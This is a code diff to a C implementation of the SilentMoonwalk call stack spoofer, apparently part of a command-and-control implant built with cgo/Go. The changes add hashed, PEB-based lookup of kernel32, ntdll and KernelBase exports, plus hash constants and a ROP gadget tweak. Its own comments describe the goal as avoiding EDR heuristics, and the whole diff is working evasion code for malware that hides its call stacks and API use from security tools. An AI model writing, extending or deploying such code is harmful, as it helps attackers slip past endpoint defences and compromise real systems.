@@ -2,9 +2,10 @@
  * SilentMoonwalk call stack spoofer (desync mode) — cgo/Go-syscall variant.
  *
  * Adapted from the Crystal-Kit loader port of SilentMoonwalk.cpp:
- *   - plain GetModuleHandleA/GetProcAddress imports (cgo performs a real
- *     link; the loader's DECLSPEC_IMPORT KERNEL32$... slots are only
- *     resolved by the PICO tool, not by any import library)
+ *   - module/export lookup by PEB and hash when SMW_USE_NDLL is defined;
+ *     otherwise the cgo-compatible GetModuleHandleA/GetProcAddress path is
+ *     used (the loader's DECLSPEC_IMPORT KERNEL32$... slots are only resolved
+ *     by the PICO tool, not by any import library)
  *   - the discovery half of spoof_call (exception-directory walks) is cached
  *     once per process: doing it on every syscall is far too slow and the
  *     repeated directory scans are themselves an EDR heuristic
@@ -19,6 +20,20 @@
 
 // clang-format on
 extern PVOID silentmoonwalk_spoof_call(PSPOOFER config);
+// clang-format on
+
+#ifdef SMW_USE_NDLL
+#include "api_hash.h"
+#include "ndll.h"
+#define SMW_HASH_KERNELBASE 0x3d59908au
+#define SMW_HASH_BASETHREADINITTHUNK 0x1b7735b5u
+#define SMW_HASH_RTLUSERTHREADSTART 0x52a2729bu
+#define SMW_MODULE(hash) c2_win_module_find_hash(hash)
+#define SMW_SYMBOL(base, hash) c2_win_module_symbol_hash((base), (hash), 0)
+#else
+#define SMW_MODULE(name) GetModuleHandleA(name)
+#define SMW_SYMBOL(base, name) GetProcAddress((base), (name))
+#endif
 
 static int rand_value(unsigned long int *next) {
   *next = *next * 1103515245 + 12345;
@@ -269,8 +284,8 @@ DWORD FindFrameSizeByAddress(HMODULE moduleBase, PRUNTIME_FUNCTION rt,
       PUNWIND_INFO unwindInfo =
           (PUNWIND_INFO)((UINT64)moduleBase + (DWORD)rt[i].UnwindData);
       DWORD stackSize = 0;
-      return GetStackFrameSizeIgnoringUwopSetFpreg(moduleBase, (PVOID)unwindInfo,
-                                                   &stackSize);
+      return GetStackFrameSizeIgnoringUwopSetFpreg(
+          moduleBase, (PVOID)unwindInfo, &stackSize);
     }
   }
 
@@ -510,7 +525,7 @@ void FindGadget(HMODULE moduleBase, PRUNTIME_FUNCTION pRuntimeFunctionTable,
       BOOL hit = FALSE;
 
       if (gadgetType == 0) {
-        if (*(WORD *)j == JMP_RBX) {
+        if (*(WORD *)j == PIVOT_CALL_RBX) {
           hit = TRUE;
         }
       } else {
@@ -580,7 +595,7 @@ static int smw_build_template(PSPOOFER config) {
 
   custom_memset(config, 0, sizeof(SPOOFER));
 
-  kernelBase = GetModuleHandleA("KernelBase.dll");
+  kernelBase = (HMODULE)SMW_MODULE(SMW_HASH_KERNELBASE);
   if (!kernelBase) {
     return 0;
   }
@@ -591,16 +606,16 @@ static int smw_build_template(PSPOOFER config) {
    * ntdll!RtlUserThreadStart + 0x21. Resolve the exports and their unwind
    * frame sizes once so the assembly can synthesise the thread-root frames
    * above the patched return address. */
-  kernel32 = GetModuleHandleA("kernel32.dll");
+  kernel32 = (HMODULE)SMW_MODULE(C2_HASH_MOD_KERNEL32);
   if (kernel32) {
     config->BaseThreadInitThunkAddress =
-        (PVOID)GetProcAddress(kernel32, "BaseThreadInitThunk");
+        (PVOID)SMW_SYMBOL(kernel32, SMW_HASH_BASETHREADINITTHUNK);
   }
 
-  ntdll = GetModuleHandleA("ntdll.dll");
+  ntdll = (HMODULE)SMW_MODULE(C2_HASH_MOD_NTDLL);
   if (ntdll) {
     config->RtlUserThreadStartAddress =
-        (PVOID)GetProcAddress(ntdll, "RtlUserThreadStart");
+        (PVOID)SMW_SYMBOL(ntdll, SMW_HASH_RTLUSERTHREADSTART);
   }
 
   if (kernel32 && config->BaseThreadInitThunkAddress) {
@@ -646,8 +661,9 @@ static int smw_build_template(PSPOOFER config) {
   FindGadget(kernelBase, rt, rtLastIndex, &stackSize, &rtSaveIndex, &skipAddRsp,
              1, config);
 
-  if (!config->FirstFrameFunctionPointer || !config->SecondFrameFunctionPointer ||
-      !config->JmpRbxGadget || !config->AddRspXGadget || !config->FirstFrameSize ||
+  if (!config->FirstFrameFunctionPointer ||
+      !config->SecondFrameFunctionPointer || !config->JmpRbxGadget ||
+      !config->AddRspXGadget || !config->FirstFrameSize ||
       !config->SecondFrameSize || !config->JmpRbxGadgetFrameSize ||
       !config->AddRspXGadgetFrameSize) {
     return 0;
